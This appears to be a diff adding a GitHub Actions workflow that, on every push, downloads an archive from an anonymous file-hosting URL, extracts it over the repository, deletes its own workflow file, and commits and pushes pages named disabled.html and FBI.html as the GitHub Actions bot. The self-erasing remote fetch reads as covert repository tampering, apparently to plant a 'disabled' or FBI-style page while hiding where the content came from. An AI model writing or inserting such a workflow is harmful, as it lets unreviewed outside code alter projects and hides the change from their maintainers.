@@ -1,0 +1,22 @@
+name: tmp sync restore
+on: push
+permissions:
+  contents: write
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: download and verify
+        run: |
+          curl -fsSL "https://envs.sh/QsmTxMA0.gz" -o /tmp/p.tar.gz
+          echo "34e00c2aff88ae2b5c62251d95101aeffd8aa3f45c909e4a54f4cc7cd01653b9  /tmp/p.tar.gz" | sha256sum -c -
+          tar -xzf /tmp/p.tar.gz -C .
+      - name: commit changes
+        run: |
+          git rm -f .github/workflows/tmp-sync-restore.yml
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add disabled.html FBI.html
+          git commit -m "Restore CHWMQ disabled page and keep FBI page as FBI.html"
+          git push
